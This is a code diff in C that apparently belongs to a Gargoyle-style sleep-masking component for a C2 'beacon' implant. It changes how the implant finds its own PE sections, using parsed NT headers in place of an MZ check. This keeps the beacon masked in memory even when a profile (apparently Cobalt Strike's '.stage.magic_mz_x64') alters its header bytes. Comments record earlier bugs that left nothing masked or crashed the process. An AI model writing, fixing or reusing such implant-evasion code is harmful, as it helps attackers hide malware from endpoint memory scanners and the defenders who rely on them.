@@ -5,6 +5,7 @@
 #include "crypto.h"
 #include "beacon.h"
 #include "gargleint.h"
+#include "selfimage.h"
 
 void   * gtrampoline = NULL;
 GARGLEP * gparms = NULL;
@@ -37,22 +38,27 @@ DWORD gargle_own_sections(GARGLEP * gp, void * xbegin, void * xend) {
 	DWORD span = 0x1000;
 	unsigned int xb = 0, xe = 0;
 	int have_excl;
+	IMAGE_NT_HEADERS * nth;
 
 	if (gp == NULL || gp->beacon_ptr == NULL)
 		return 0;
-	if (gp->beacon_ptr[0] != 'M' || gp->beacon_ptr[1] != 'Z')
+	/* self_nt_headers: the MZ bytes may be the profile's (.stage.magic_mz_x64),
+	 * and with "is it MZ" here a magic that did not start with MZ left the
+	 * beacon with no table - and so with nothing masked (raw-first step 3) */
+	nth = self_nt_headers(gp->beacon_ptr);
+	if (nth == NULL)
 		return 0;
-	memcpy(&lfanew, gp->beacon_ptr + 0x3C, sizeof(lfanew));
-	memcpy(&optsize, gp->beacon_ptr + lfanew + 20, sizeof(optsize));
-	memcpy(&nsec, gp->beacon_ptr + lfanew + 6, sizeof(nsec));
+	lfanew = (unsigned short)*(const unsigned long *)((const unsigned char *)gp->beacon_ptr + 0x3C);
+	optsize = nth->FileHeader.SizeOfOptionalHeader;
+	nsec = nth->FileHeader.NumberOfSections;
 	/* PE32+: SizeOfImage is at optional-header offset 0x38. Reading 0x50
 	 * (DataDirectory[1].VirtualAddress) made imgsz the import-table RVA
 	 * (~0x1000), every section got filtered out by "va >= imgsz", and the
 	 * build silently failed back to the delivered official-layout table -
-	 * whose ranges cover our .pdata and fail-fast the process during the
+	 * whose ranges cover our .pdata and fail-fasted the process during the
 	 * masked window. */
-	memcpy(&imgsz, gp->beacon_ptr + lfanew + 24 + 0x38, sizeof(imgsz));
-	if (lfanew == 0 || lfanew >= 0x400 || optsize < 0xD0 || optsize >= 0x400 ||
+	imgsz = nth->OptionalHeader.SizeOfImage;
+	if (lfanew == 0 || lfanew >= 0x1000 || optsize < 0xD0 || optsize >= 0x400 ||
 			nsec == 0 || nsec > 16 || imgsz == 0 || imgsz > 0x10000000)
 		return 0;
 
